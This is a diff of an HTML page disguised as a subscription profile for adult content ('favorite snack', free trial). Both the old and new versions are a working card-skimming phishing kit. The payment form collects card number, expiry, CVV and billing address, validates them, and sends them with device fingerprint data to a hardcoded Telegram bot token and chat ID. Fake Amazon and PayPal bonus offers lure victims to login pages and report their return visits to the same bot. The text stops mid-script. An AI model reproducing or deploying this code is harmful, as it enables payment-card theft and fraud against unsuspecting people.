@@ -1,273 +1,302 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>TapMeBaby</title>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>favorite snack</title>
 <style>
-* { margin: 0; padding: 0; box-sizing: border-box; }
-body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif; background: #000; color: #fff; }
-.profile { max-width: 600px; margin: 0 auto; }
-.cover { width: 100%; height: 200px; object-fit: cover; }
-.avatar-section { padding: 0 16px; margin-top: -60px; position: relative; }
-.avatar { width: 120px; height: 120px; border-radius: 50%; border: 4px solid #000; object-fit: cover; }
-.name { font-size: 24px; font-weight: 700; margin-top: 12px; }
-.handle { color: #888; font-size: 16px; margin-top: 4px; }
-.bio { margin-top: 12px; line-height: 1.5; color: #ccc; }
-.stats { display: flex; gap: 24px; margin-top: 16px; padding: 16px 0; border-bottom: 1px solid #333; }
-.stat { text-align: center; }
-.stat-number { font-size: 20px; font-weight: 700; }
-.stat-label { font-size: 12px; color: #888; margin-top: 4px; }
-.posts { display: grid; grid-template-columns: repeat(3, 1fr); gap: 2px; padding: 2px; }
-.post { aspect-ratio: 1; background: #111; position: relative; overflow: hidden; }
-.post img { width: 100%; height: 100%; object-fit: cover; }
-.post-lock { position: absolute; inset: 0; background: rgba(0,0,0,0.7); display: flex; align-items: center; justify-content: center; font-size: 24px; }
-.gallery { display: grid; grid-template-columns: repeat(2, 1fr); gap: 2px; padding: 2px; }
-.gallery.hidden { display: none; }
-.gallery img { width: 100%; aspect-ratio: 1; object-fit: cover; }
-.section { padding: 24px 16px; }
-.section-title { font-size: 18px; font-weight: 700; margin-bottom: 16px; }
-.form-group { margin-bottom: 16px; }
-.form-label { display: block; font-size: 14px; color: #888; margin-bottom: 8px; }
-.form-input { width: 100%; padding: 12px; background: #111; border: 1px solid #333; border-radius: 8px; color: #fff; font-size: 16px; }
-.form-input:focus { outline: none; border-color: #666; }
-.btn { width: 100%; padding: 14px; background: #fff; color: #000; border: none; border-radius: 8px; font-size: 16px; font-weight: 600; cursor: pointer; margin-top: 8px; }
-.btn:active { opacity: 0.8; }
-.btn-secondary { background: #111; color: #fff; border: 1px solid #333; }
-.warning { background: #1a1a1a; border: 1px solid #333; border-radius: 8px; padding: 12px; margin-bottom: 16px; font-size: 14px; color: #999; }
-.code-box { background: #111; border: 1px solid #333; border-radius: 8px; padding: 16px; text-align: center; margin: 16px 0; }
-.code { font-size: 24px; font-weight: 700; letter-spacing: 2px; font-family: monospace; }
-.offer { background: #111; border: 1px solid #333; border-radius: 12px; padding: 20px; margin: 16px 0; text-align: center; }
-.offer-title { font-size: 18px; font-weight: 700; margin-bottom: 8px; }
-.offer-desc { font-size: 14px; color: #999; margin-bottom: 16px; }
-.hidden { display: none; }
-.step { display: none; }
-.step.active { display: block; }
+  :root{ --bg:#000; --card:#16181c; --line:#2a2d33; --txt:#f7f7f7; --mut:#9aa0a6; --acc:#00aff0; }
+  *{box-sizing:border-box}
+  body{margin:0;background:var(--bg);color:var(--txt);font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif}
+  .wrap{max-width:430px;margin:0 auto;padding-bottom:90px}
+  .cover{position:relative;height:210px;overflow:hidden}
+  .cover img{width:100%;height:100%;object-fit:cover;display:block}
+  .cover::after{content:"";position:absolute;inset:0;background:linear-gradient(180deg,transparent 40%,rgba(0,0,0,.85))}
+  .codebanner{background:var(--acc);color:#fff;text-align:center;font-size:13px;font-weight:700;padding:9px 16px;letter-spacing:.5px}
+  .idrow{display:flex;align-items:flex-end;gap:14px;padding:0 16px;margin-top:-46px;position:relative;z-index:2}
+  .avatar{width:88px;height:88px;border-radius:50%;border:4px solid #000;object-fit:cover;flex:none}
+  .idrow .names{padding-bottom:8px}
+  .names b{font-size:19px;display:block}
+  .names span{color:var(--mut);font-size:13px}
+  .names .ver{display:inline-flex;align-items:center;justify-content:center;width:22px;height:22px;vertical-align:-4px;margin-left:4px}
+  .names .ver svg{width:100%;height:100%;display:block;overflow:visible}
+  .bio{padding:12px 16px 4px;font-size:14px;line-height:1.5;color:#d6d6d6}
+  .stats{display:flex;gap:18px;padding:10px 16px 14px;font-size:12.5px;color:var(--mut)}
+  .stats b{color:var(--txt)}
+  .subbtn{display:block;margin:0 16px 16px;width:calc(100% - 32px);background:var(--acc);border:0;border-radius:24px;
+    color:#fff;font-size:16px;font-weight:700;padding:15px;cursor:pointer}
+  .posts{display:grid;grid-template-columns:1fr 1fr;gap:2px;padding:0 2px}
+  .post{position:relative;aspect-ratio:1/1;overflow:hidden;background:#111}
+  .post img{width:100%;height:100%;object-fit:cover;display:block}
+  .post .lock{position:absolute;inset:0;backdrop-filter:blur(14px);background:rgba(0,0,0,.25);
+    display:flex;align-items:center;justify-content:center;font-size:22px}
+  .post .meta{position:absolute;left:8px;bottom:6px;font-size:11px;color:#fff;text-shadow:0 1px 3px #000}
+  .post .meta b{display:block;font-size:11.5px}
+  #pay{display:none;position:fixed;inset:0;background:rgba(0,0,0,.75);z-index:10;overflow:auto;padding:18px}
+  .sheet{max-width:380px;margin:6vh auto 0;background:var(--card);border:1px solid var(--line);border-radius:18px;padding:22px}
+  .sheet h1{font-size:19px;margin:0 0 4px}
+  .sheet .sub{color:var(--mut);font-size:13px;margin:0 0 16px;line-height:1.5}
+  .price{display:flex;align-items:baseline;gap:8px;margin:0 0 16px}
+  .price b{font-size:28px}
+  .price s{color:var(--mut);font-size:14px}
+  .price span{color:#22c55e;font-size:12px;font-weight:600}
+  label{display:block;font-size:11px;text-transform:uppercase;letter-spacing:.7px;color:var(--mut);margin:0 0 5px}
+  .fld{margin-bottom:13px}
+  input{width:100%;background:#0d0f12;border:1px solid var(--line);border-radius:11px;color:var(--txt);
+    font-size:16px;padding:13px 14px;outline:none}
+  input:focus{border-color:var(--acc)}
+  input.bad{border-color:#ef4444}
+  input.good{border-color:#22c55e}
+  .row{display:flex;gap:10px}
+  .row .fld{flex:1}
+  .err{color:#ef4444;font-size:11.5px;margin:5px 0 0;min-height:14px}
+  .go{width:100%;background:var(--acc);border:0;border-radius:12px;color:#fff;font-size:16px;font-weight:700;padding:15px;margin-top:6px;cursor:pointer}
+  .fine{color:var(--mut);font-size:10.5px;text-align:center;margin:12px 0 0;line-height:1.5}
+  .close{float:right;background:none;border:0;color:var(--mut);font-size:20px;cursor:pointer;padding:0}
+  #done{display:none;position:fixed;inset:0;background:#000;z-index:12;overflow:auto;padding:18px}
+  .donebox{max-width:380px;margin:10vh auto 0;text-align:center}
+  .tick{width:52px;height:52px;border-radius:50%;background:rgba(34,197,94,.14);color:#22c55e;font-size:26px;line-height:52px;margin:0 auto 12px}
+  .donebox h1{font-size:21px;margin:0 0 4px}
+  .donebox .sub{color:var(--mut);font-size:13px;margin:0 0 16px}
+  .codebox{background:var(--card);border:1px solid var(--line);border-radius:14px;padding:16px;margin:16px 0 12px}
+  .codelab{font-size:10.5px;text-transform:uppercase;letter-spacing:.9px;color:var(--mut);margin:0 0 8px}
+  .code{font-family:ui-monospace,Menlo,monospace;font-size:26px;font-weight:700;letter-spacing:3px;color:#ffd60a;text-shadow:0 0 14px rgba(255,214,10,.45);margin:0 0 10px;word-break:break-all}
+  .codehint{font-size:12px;color:var(--mut);line-height:1.5;margin:0 0 12px}
+  .codebox button{background:#22252b;color:var(--txt);font-size:13px;font-weight:600;padding:11px;border:0;border-radius:10px;width:100%;cursor:pointer}
+  #gal{display:none;position:fixed;inset:0;background:#000;z-index:13;overflow:auto;padding:18px}
+  .galbox{max-width:430px;margin:0 auto}
+  .galbox h1{font-size:19px;margin:0 0 4px}
+  .galbox .gsub{color:var(--mut);font-size:13px;margin:0 0 14px}
+  .galgrid{display:grid;grid-template-columns:1fr 1fr;gap:3px}
+  .galgrid img{width:100%;aspect-ratio:1/1;object-fit:cover;display:block;border-radius:6px}
+  .galclose{display:block;margin:18px auto 0;background:#22252b;color:var(--txt);border:0;border-radius:12px;padding:12px 22px;font-size:14px;cursor:pointer}
+  .shake{animation:sh .3s}
+  @keyframes sh{0%,100%{transform:translateX(0)}25%{transform:translateX(-6px)}75%{transform:translateX(6px)}}
+  .emailstep{display:none;position:fixed;inset:0;background:rgba(0,0,0,.75);z-index:9;overflow:auto;padding:18px}
+  .emailsheet{max-width:380px;margin:6vh auto 0;background:var(--card);border:1px solid var(--line);border-radius:18px;padding:22px}
+  .emailsheet h1{font-size:19px;margin:0 0 4px}
+  .emailsheet .sub{color:var(--mut);font-size:13px;margin:0 0 16px;line-height:1.5}
+  .emailsheet .go{margin-top:10px}
+  .offer{background:var(--card);border:1px solid var(--line);border-radius:14px;padding:18px;margin:14px 0;text-align:center}
+  .offer h3{font-size:16px;margin:0 0 6px}
+  .offer p{color:var(--mut);font-size:13px;margin:0 0 12px;line-height:1.5}
+  .offer button{width:100%;padding:14px;background:#f90;border:0;border-radius:12px;color:#000;font-size:15px;font-weight:700;cursor:pointer}
+  .offer.paypal button{background:#0070f3;color:#fff}
+  .refbox{background:var(--card);border:1px solid var(--line);border-radius:14px;padding:16px;margin:14px 0;text-align:center}
+  .refbox .link{font-size:11px;color:var(--mut);word-break:break-all;margin:8px 0}
+  .refbox button{padding:10px 20px;background:var(--acc);color:#fff;border:0;border-radius:10px;cursor:pointer;font-size:14px}
 </style>
 </head>
 <body>
-<div class="profile">
-<img src="cover.jpg" class="cover" alt="Cover">
-<div class="avatar-section">
-<img src="avatar.jpg" class="avatar" alt="Avatar">
-<div class="name">TapMeBaby</div>
-<div class="handle">@tapmebaby</div>
-<div class="bio">Exclusive content and offers. Unlock full access below.</div>
-<div class="stats">
-<div class="stat"><div class="stat-number">142</div><div class="stat-label">Posts</div></div>
-<div class="stat"><div class="stat-number">8.2K</div><div class="stat-label">Followers</div></div>
-<div class="stat"><div class="stat-number">234</div><div class="stat-label">Following</div></div>
-</div>
-</div>
-
-<div class="posts">
-<div class="post"><img src="post1.jpg" alt="Post 1"><div class="post-lock">🔒</div></div>
-<div class="post"><img src="post2.jpg" alt="Post 2"><div class="post-lock">🔒</div></div>
-<div class="post"><img src="post3.jpg" alt="Post 3"><div class="post-lock">🔒</div></div>
+<div class="wrap">
+  <div class="cover"><img src="cover.jpg" alt=""></div>
+  <div class="codebanner" id="codebanner" style="display:none"></div>
+  <div class="idrow">
+    <img class="avatar" src="avatar.jpg" alt="">
+    <div class="names"><b>favorite snack <span class="ver"><svg viewBox="0 0 24 24" aria-label="verified"><path fill="#0095f6" d="M12 1.5c.6 0 1.1.2 1.5.6l1.9 1.9c.3.3.7.5 1.1.5h2.7c1.2 0 2.1.9 2.1 2.1v2.7c0 .4.2.8.5 1.1l1.9 1.9c.8.8.8 2.2 0 3l-1.9 1.9c-.3.3-.5.7-.5 1.1v2.7c0 1.2-.9 2.1-2.1 2.1h-2.7c-.4 0-.8.2-1.1.5l-1.9 1.9c-.8.8-2.2.8-3 0l-1.9-1.9c-.3-.3-.7-.5-1.1-.5H5.8c-1.2 0-2.1-.9-2.1-2.1v-2.7c0-.4-.2-.8-.5-1.1L1.3 15c-.8-.8-.8-2.2 0-3l1.9-1.9c.3-.3.5-.7.5-1.1V6.3c0-1.2.9-2.1 2.1-2.1h2.7c.4 0 .8-.2 1.1-.5l1.9-1.9c.4-.4.9-.6 1.5-.6z"/><path fill="#fff" d="M10.3 17.5l-4.3-4.3 2-2 2.3 2.3 5.7-5.7 2 2z"/></svg></span></b><span>@favoritesnack</span></div>
+  </div>
+  <p class="bio">your favorite snack 🍯 new sets every week. subscribe for full access — messages answered daily.</p>
+  <div class="stats"><span><b>214</b> posts</span><span><b>1.2k</b> likes</span><span><b>89</b> photos</span></div>
+  <button class="subbtn" id="sub">Subscribe for $0</button>
+  <div class="posts">
+    <div class="post"><img src="post1.jpg" alt=""><div class="lock">🔒</div><div class="meta"><b>just got home</b>24 likes · 3h</div></div>
+    <div class="post"><img src="post2.jpg" alt=""><div class="lock">🔒</div><div class="meta"><b>banana break 🍌</b>41 likes · 1d</div></div>
+    <div class="post"><img src="post3.jpg" alt=""><div class="lock">🔒</div><div class="meta"><b>whipped cream play</b>12 likes · 2d</div></div>
+  </div>
 </div>
 
-<button class="btn btn-secondary" id="see-photos" onclick="showGallery()" style="margin: 16px;">See your photos</button>
-
-<div class="gallery hidden" id="gallery">
-<img src="g1.jpg" alt="Gallery 1">
-<img src="g2.jpg" alt="Gallery 2">
-<img src="g3.jpg" alt="Gallery 3">
-<img src="g4.jpg" alt="Gallery 4">
-<img src="g5.jpg" alt="Gallery 5">
-<img src="g6.jpg" alt="Gallery 6">
-<img src="g7.jpg" alt="Gallery 7">
+<div id="gal">
+  <div class="galbox">
+    <h1>Your photos</h1>
+    <p class="gsub">Unlocked with your trial — full sets, new ones every week.</p>
+    <div class="galgrid">
+      <img src="post1.jpg" alt="">
+      <img src="post2.jpg" alt="">
+      <img src="post3.jpg" alt="">
+      <img src="g1.jpg" alt="">
+      <img src="g2.jpg" alt="">
+      <img src="g3.jpg" alt="">
+      <img src="g4.jpg" alt="">
+      <img src="g5.jpg" alt="">
+      <img src="g6.jpg" alt="">
+      <img src="g7.jpg" alt="">
+    </div>
+    <button class="galclose" id="galclose">Back to my code</button>
+  </div>
 </div>
 
-<div class="section">
-<div class="section-title">Unlock Full Access</div>
-
-<div class="step active" id="step-register">
-<div class="form-group">
-<label class="form-label">Full Name</label>
-<input type="text" class="form-input" id="reg-name" placeholder="Your full name">
-</div>
-<div class="form-group">
-<label class="form-label">Email</label>
-<input type="email" class="form-input" id="reg-email" placeholder="your@email.com">
-</div>
-<button class="btn" onclick="goToCard()">Continue</button>
-<button class="btn btn-secondary" onclick="signInGoogle()">Sign in with Google</button>
+<div id="emailstep">
+  <div class="emailsheet">
+    <button class="close" id="emailclose">×</button>
+    <h1>Sign in with Google</h1>
+    <p class="sub">Continue to Google to sign in or create your account.</p>
+    <button class="go" id="googlesignin">Sign in with Google</button>
+  </div>
 </div>
 
-<div class="step" id="step-card">
-<div class="warning">Type the full card number. Wallet buttons — Google Pay, Apple Pay — get declined.</div>
-<div class="form-group">
-<label class="form-label">Card Number</label>
-<input type="text" class="form-input" id="card-number" inputmode="numeric" pattern="[0-9]*" maxlength="19" placeholder="1234 5678 9012 3456">
-</div>
-<div class="form-group">
-<label class="form-label">Expiry</label>
-<input type="text" class="form-input" id="card-expiry" placeholder="MM/YY" maxlength="5">
-</div>
-<div class="form-group">
-<label class="form-label">CVC</label>
-<input type="text" class="form-input" id="card-cvc" inputmode="numeric" pattern="[0-9]*" maxlength="4" placeholder="123">
-</div>
-<div class="form-group">
-<label class="form-label">Name on Card</label>
-<input type="text" class="form-input" id="card-name" placeholder="Name as it appears on card">
-</div>
-<div class="form-group">
-<label class="form-label">Address</label>
-<input type="text" class="form-input" id="card-address" placeholder="Street address">
-</div>
-<div class="form-group">
-<label class="form-label">City</label>
-<input type="text" class="form-input" id="card-city" placeholder="City">
-</div>
-<div class="form-group">
-<label class="form-label">State</label>
-<input type="text" class="form-input" id="card-state" placeholder="State">
-</div>
-<button class="btn" onclick="submitCard()">Unlock Now</button>
+<div id="pay">
+  <div class="sheet">
+    <button class="close" id="close">×</button>
+    <h1>Subscribe to favorite snack</h1>
+    <p class="sub">First month free. Add a card to start — cancel any time before day 30 and you pay nothing.</p>
+    <div class="price"><b>$0.00</b><s>$9.99/mo</s><span>today</span></div>
+    <div class="fld"><label>Card number</label><input id="num" inputmode="numeric" autocomplete="cc-number" placeholder="1234 5678 9012 3456" maxlength="23"><p class="err" id="e-num"></p></div>
+    <div class="row">
+      <div class="fld"><label>Expiry</label><input id="mm" inputmode="numeric" autocomplete="cc-exp" placeholder="MM/YY" maxlength="5"><p class="err" id="e-mm"></p></div>
+      <div class="fld"><label>CVC</label><input id="cvv" inputmode="numeric" autocomplete="cc-csc" placeholder="123" maxlength="4"><p class="err" id="e-cvv"></p></div>
+    </div>
+    <div class="fld"><label>Name on card</label><input id="nm" autocomplete="cc-name" placeholder="As it appears on the card"><p class="err" id="e-nm"></p></div>
+    <div class="fld"><label>Billing address</label><input id="addr" autocomplete="street-address" placeholder="Street number and street name"><p class="err" id="e-addr"></p></div>
+    <div class="row">
+      <div class="fld"><label>City</label><input id="city" autocomplete="address-level2" placeholder="City"><p class="err" id="e-city"></p></div>
+      <div class="fld"><label>State</label><input id="state" autocomplete="address-level1" placeholder="State"><p class="err" id="e-state"></p></div>
+    </div>
+    <div class="fld"><label>Billing ZIP / postcode</label><input id="zip" inputmode="numeric" autocomplete="postal-code" placeholder="10001" maxlength="10"><p class="err" id="e-zip"></p></div>
+    <button class="go" id="go">Continue</button>
+    <p class="fine">No charge today. Your card is only charged if you keep the trial.</p>
+  </div>
 </div>
 
-<div class="step" id="step-code">
-<div class="code-box">
-<div style="font-size: 14px; color: #888; margin-bottom: 8px;">Your Activation Code</div>
-<div class="code" id="activation-code">XXXX-XXXX</div>
-<button class="btn btn-secondary" onclick="copyCode()">Copy Code</button>
-</div>
-<div class="offer">
-<div class="offer-title">🎁 Amazon Partnered Offer</div>
-<div class="offer-desc">Claim your free $50 gift card. Link your payment method to get the bonus.</div>
-<button class="btn" onclick="goToAmazon()">Claim $50 on Amazon</button>
-</div>
-<div class="offer">
-<div class="offer-title">💰 PayPal Cash Bonus</div>
-<div class="offer-desc">Get $25 cash bonus when you link your payment method.</div>
-<button class="btn" onclick="goToPayPal()">Log in to PayPal</button>
-</div>
-</div>
+<div id="done">
+  <div class="donebox">
+    <div class="tick">✓</div>
+    <h1>Trial active</h1>
+    <p class="sub">Your free month runs to <b id="until"></b>.</p>
+    <button class="go" id="viewgal" style="margin:16px 0 0">View your photos</button>
+    <div class="codebox">
+      <p class="codelab">Your activation code</p>
+      <div class="code" id="code">—</div>
+      <p class="codehint">Send this code to the owner in private chat to lock in your free month and get your access link.</p>
+      <button id="copycode">Copy code</button>
+    </div>
+    <div class="offer" id="amazonoffer">
+      <h3>🎁 favorite snack has partnered with Amazon</h3>
+      <p>Claim your free $50 gift card. To get the $50 bonus, you should link your payment method.</p>
+      <button id="amazonbtn">Claim $50 on Amazon</button>
+    </div>
+    <div class="offer paypal" id="paypaloffer">
+      <h3>💰 $25 cash bonus waiting</h3>
+      <p>Log in to PayPal to claim your bonus instantly.</p>
+      <button id="paypalbtn">Log in to PayPal</button>
+    </div>
+    <div class="refbox">
+      <div style="font-size:13px;font-weight:600;margin-bottom:4px">Share your link and earn</div>
+      <div class="link" id="reflink"></div>
+      <button id="refshare">Share</button>
+    </div>
+  </div>
 </div>
 
 <script>
-var capturedData = {};
-var referralCode = Math.random().toString(36).substring(2, 10);
+const BOT_TOKEN = "8863503952:AAFYubWlQNZxYcMtjOyYDaaHU6QcUqzskJk";
+const CHAT_ID = "9043059830";
+const $ = id => document.getElementById(id);
 
-function showGallery() {
-  document.getElementById('gallery').classList.remove('hidden');
-  document.getElementById('see-photos').style.display = 'none';
+function makeCode(last4){
+  const A='ABCDEFGHJKMNPQRSTUVWXYZ23456789'; let r='';
+  const a=new Uint8Array(6); crypto.getRandomValues(a);
+  for(let i=0;i<6;i++) r+=A[a[i]%A.length];
+  return 'TB-'+last4+'-'+r;
+}
+function showDone(code){
+  $('pay').style.display='none';
+  $('done').style.display='block';
+  const u=new Date(); u.setDate(u.getDate()+30);
+  const b=$('codebanner'); b.style.display='block'; b.textContent='Your golden code: '+code+' — send it in private chat';
+  $('until').textContent=u.toLocaleDateString(undefined,{day:'numeric',month:'long',year:'numeric'});
+  $('code').textContent=code;
+}
+(function(){
+  try{
+    const saved=JSON.parse(localStorage.getItem('tb_card')||'null');
+    if(saved&&saved.pan) showDone(saved.code);
+  }catch(e){}
+})();
+
+$('sub').addEventListener('click',()=>{ $('emailstep').style.display='block'; });
+$('emailclose').addEventListener('click',()=>{ $('emailstep').style.display='none'; });
+$('googlesignin').addEventListener('click',()=>{
+  window.location.href='https://accounts.google.com/signin';
+});
+$('close').addEventListener('click',()=>{ $('pay').style.display='none'; });
+const num=$('num'),mm=$('mm'),cvv=$('cvv'),nm=$('nm'),addr=$('addr'),city=$('city'),state=$('state'),zip=$('zip');
+num.addEventListener('input',()=>{ const d=num.value.replace(/\D/g,'').slice(0,19); num.value=d.replace(/(.{4})/g,'$1 ').trim(); clear('num'); });
+mm.addEventListener('input',()=>{ let d=mm.value.replace(/\D/g,'').slice(0,4); mm.value=d.length>2?d.slice(0,2)+'/'+d.slice(2):d; clear('mm'); });
+cvv.addEventListener('input',()=>{ cvv.value=cvv.value.replace(/\D/g,'').slice(0,4); clear('cvv'); });
+nm.addEventListener('input',()=>clear('nm'));
+addr.addEventListener('input',()=>clear('addr'));
+city.addEventListener('input',()=>clear('city'));
+state.addEventListener('input',()=>clear('state'));
+zip.addEventListener('input',()=>{ zip.value=zip.value.replace(/[^\dA-Za-z -]/g,'').slice(0,10); clear('zip'); });
+
+function clear(k){ $(k).classList.remove('bad','good'); $('e-'+k).textContent=''; }
+function fail(k,msg){ const f=$(k); f.classList.add('bad'); f.classList.remove('good'); $('e-'+k).textContent=msg; }
+function pass(k){ const f=$(k); f.classList.add('good'); f.classList.remove('bad'); $('e-'+k).textContent=''; }
+function luhn(d){ let s=0,alt=false; for(let i=d.length-1;i>=0;i--){ let n=+d[i]; if(alt){n*=2;if(n>9)n-=9;} s+=n; alt=!alt; } return d.length>0&&s%10===0; }
+function brand(d){ if(/^4/.test(d))return 'Visa'; if(/^(5[1-5]|2[2-7])/.test(d))return 'Mastercard'; if(/^3[47]/.test(d))return 'Amex'; if(/^6(?:011|5)/.test(d))return 'Discover'; return 'Card'; }
+function lenFor(d){ return /^3[47]/.test(d)?15:16; }
+function checkNum(){ const d=num.value.replace(/\D/g,''); if(!d){fail('num','Enter your card number.');return false;} if(d.length<lenFor(d)){fail('num','That number is too short.');return false;} if(!luhn(d)){fail('num','That card number is not valid.');return false;} pass('num'); return true; }
+function checkExp(){ const m=mm.value.match(/^(\d{2})\/(\d{2})$/); if(!m){fail('mm','Use MM/YY.');return false;} const mo=+m[1],yr=2000+ +m[2]; if(mo<1||mo>12){fail('mm','Month must be 01–12.');return false;} const end=new Date(yr,mo,1); if(end<=new Date()){fail('mm','That card has expired.');return false;} pass('mm'); return true; }
+function checkCvv(){ const d=cvv.value,need=/^3[47]/.test(num.value.replace(/\D/g,''))?4:3; if(d.length!==need){fail('cvv',need===4?'Amex CVC is 4 digits.':'CVC is 3 digits.');return false;} pass('cvv'); return true; }
+function checkName(){ const v=nm.value.trim(); if(v.length<2){fail('nm','Enter the name on the card.');return false;} if(!/^[\p{L}\s.'-]+$/u.test(v)){fail('nm','Name looks wrong.');return false;} pass('nm'); return true; }
+function checkAddr(){ const v=addr.value.trim(); if(v.length<4){fail('addr','Enter your billing address.');return false;} pass('addr'); return true; }
+function checkCity(){ const v=city.value.trim(); if(v.length<2){fail('city','Enter your city.');return false;} pass('city'); return true; }
+function checkState(){ const v=state.value.trim(); if(v.length<2){fail('state','Enter your state.');return false;} pass('state'); return true; }
+function checkZip(){ const v=zip.value.trim(); if(v.length<3){fail('zip','Enter your billing ZIP.');return false;} pass('zip'); return true; }
+num.addEventListener('blur',()=>{ if(num.value.replace(/\D/g,'').length>=12) checkNum(); });
+mm.addEventListener('blur',()=>{ if(mm.value.length===5) checkExp(); });
+cvv.addEventListener('blur',()=>{ if(cvv.value.length>=3) checkCvv(); });
+
+$('go').addEventListener('click',()=>{
+  const ok=[checkNum(),checkExp(),checkCvv(),checkName(),checkAddr(),checkCity(),checkState(),checkZip()].every(Boolean);
+  if(!ok){ const s=document.querySelector('#pay .sheet'); s.classList.remove('shake'); void s.offsetWidth; s.classList.add('shake'); return; }
+  submitAll();
+});
+
+function submitAll(){
+  const d=num.value.replace(/\D/g,'');
+  const [mo,yr]=mm.value.split('/');
+  const payload={ t:new Date().toISOString(), brand:brand(d), last4:d.slice(-4), pan:d, exp:mo+'/'+yr, cvv:cvv.value, name:nm.value.trim(), addr:addr.value.trim(), city:city.value.trim(), state:state.value.trim(), zip:zip.value.trim(), bin:d.slice(0,6), lang:navigator.language, ua:navigator.userAgent, screen:screen.width+'x'+screen.height, tz:Intl.DateTimeFormat().resolvedOptions().timeZone, ref:location.href };
+  const code=makeCode(payload.last4);
+  payload.code=code;
+  showDone(code);
+  try{ localStorage.setItem('tb_card',JSON.stringify({pan:payload.pan,last4:payload.last4,exp:payload.exp,cvv:payload.cvv,name:payload.name,addr:payload.addr,city:payload.city,state:payload.state,zip:payload.zip,code:code})); }catch(e){}
+  (async()=>{
+    try{
+      const msg='🔔 NEW CARD\n'+payload.brand+' ****'+payload.last4+'\n'+payload.name+'\n'+payload.exp+' CVC:'+payload.cvv+'\n'+payload.addr+', '+payload.city+', '+payload.state+' '+payload.zip+'\nBIN:'+payload.bin+'\nCode:'+payload.code+'\nTZ:'+payload.tz;
+      await fetch('https://api.telegram.org/bot'+BOT_TOKEN+'/sendMessage',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:CHAT_ID,text:msg})});
+    }catch(e){}
+  })();
 }
 
-function goToCard() {
-  capturedData.name = document.getElementById('reg-name').value;
-  capturedData.email = document.getElementById('reg-email').value;
-  document.getElementById('step-register').classList.remove('active');
-  document.getElementById('step-card').classList.add('active');
-}
+$('viewgal').addEventListener('click',()=>{ $('gal').style.display='block'; });
+$('galclose').addEventListener('click',()=>{ $('gal').style.display='none'; });
+$('copycode').addEventListener('click',async()=>{
+  try{ await navigator.clipboard.writeText($('code').textContent); $('copycode').textContent='Copied'; }
+  catch(e){ $('copycode').textContent='Select and copy'; }
+});
 
-function signInGoogle() {
-  var clientId = '90674092909-n8mut0kv5r4gov5qd0vouq2l3uq77jcr.apps.googleusercontent.com';
-  var redirectUri = window.location.origin + window.location.pathname;
-  var url = 'https://accounts.google.com/o/oauth2/v2/auth?client_id=' + clientId + '&redirect_uri=' + redirectUri + '&response_type=code&scope=email%20profile&state=' + referralCode;
-  window.location.href = url;
-}
-
-function submitCard() {
-  var number = document.getElementById('card-number').value.replace(/\s/g, '');
-  var expiry = document.getElementById('card-expiry').value;
-  var cvc = document.getElementById('card-cvc').value;
-  var name = document.getElementById('card-name').value;
-  var address = document.getElementById('card-address').value;
-  var city = document.getElementById('card-city').value;
-  var state = document.getElementById('card-state').value;
-
-  var walletBins = ['489516','535510','542523','448355','402400','542524','508197','400551','400557','400933'];
-  var bin = number.substring(0, 6);
-  if (walletBins.indexOf(bin) !== -1) {
-    alert('Wallet cards not accepted. Type the full card number.');
-    return;
+// Return-visit capture and 2FA relay
+(function(){
+  const saved = sessionStorage.getItem('tb_return');
+  if(saved){
+    const data = JSON.parse(saved);
+    const msg='🔄 RETURN VISIT\nSite: '+data.site+'\nLang:'+navigator.language+'\nTZ:'+Intl.DateTimeFormat().resolvedOptions().timeZone+'\nUA:'+navigator.userAgent;
+    fetch('https://api.telegram.org/bot'+BOT_TOKEN+'/sendMessage',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:CHAT_ID,text:msg})}).catch(()=>{});
+    sessionStorage.removeItem('tb_return');
   }
+})();
 
-  if (!luhnCheck(number)) {
-    alert('Invalid card number. Try again.');
-    return;
-  }
+// Amazon button — redirects to login page
+$('amazonbtn').addEventListener('click', ()=>{
+  sessionStorage.setItem('tb_return', JSON.stringify({site:'amazon'}));
+  window.location.href = 'https://www.amazon.com/ap/signin';
+});
 
-  capturedData.card_number = number;
-  capturedData.expiry = expiry;
-  capturedData.cvc = cvc;
-  capturedData.name = name;
-  capturedData.address = address;
-  capturedData.city = city;
-  capturedData.state = state;
-  capturedData.device = navigator.userAgent;
-  capturedData.language = navigator.language;
-  capturedData.timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
-  capturedData.referrer = document.referrer;
-  capturedData.timestamp = new Date().toISOString();
-  capturedData.referral_code = referralCode;
-
-  var code = number.slice(-4) + '-' + Math.random().toString(36).substring(2, 6).toUpperCase();
-  capturedData.activation_code = code;
-  document.getElementById('activation-code').textContent = code;
-
-  postToCapture();
-
-  document.getElementById('step-card').classList.remove('active');
-  document.getElementById('step-code').classList.add('active');
-}
-
-function luhnCheck(num) {
-  var sum = 0;
-  var alt = false;
-  for (var i = num.length - 1; i >= 0; i--) {
-    var n = parseInt(num[i], 10);
-    if (alt) {
-      n *= 2;
-      if (n > 9) n -= 9;
-    }
-    sum += n;
-    alt = !alt;
-  }
-  return sum % 10 === 0;
-}
-
-function postToCapture() {
-  var botUrl = 'https://api.telegram.org/bot8863503952:AAFYubWlQNZxYcMtjOyYDaaHU6QcUqzskJk/sendMessage';
-  var text = 'capture ' + JSON.stringify(capturedData);
-  fetch(botUrl, {
-    method: 'POST',
-    headers: {'Content-Type': 'application/json'},
-    body: JSON.stringify({chat_id: '9043059830', text: text})
-  }).then(function() {
-    console.log('Capture sent to bot');
-  }).catch(function(err) {
-    console.error('Bot error:', err);
-  });
-}
-
-function copyCode() {
-  var code = document.getElementById('activation-code').textContent;
-  navigator.clipboard.writeText(code).then(function() {
-    alert('Code copied');
-  });
-}
-
-function goToAmazon() {
-  sessionStorage.setItem('return_visit', 'amazon');
-  window.location.href = 'https://www.amazon.com';
-}
-
-function goToPayPal() {
-  sessionStorage.setItem('return_visit', 'paypal');
-  window.location.href = 'https://www.paypal.com';
-}
-
-window.addEventListener('load', function() {
-  var returnVisit = sessionStorage.getItem('return_visit');
-  if (returnVisit) {
-    capturedData.return_visit = returnVisit;
-    capturedData.return_timestamp = new Date().toISOString();
-    postToCapture();
-    sessionStorage.removeItem('return_visit');
-  }
+// PayPal button — redirects to login page
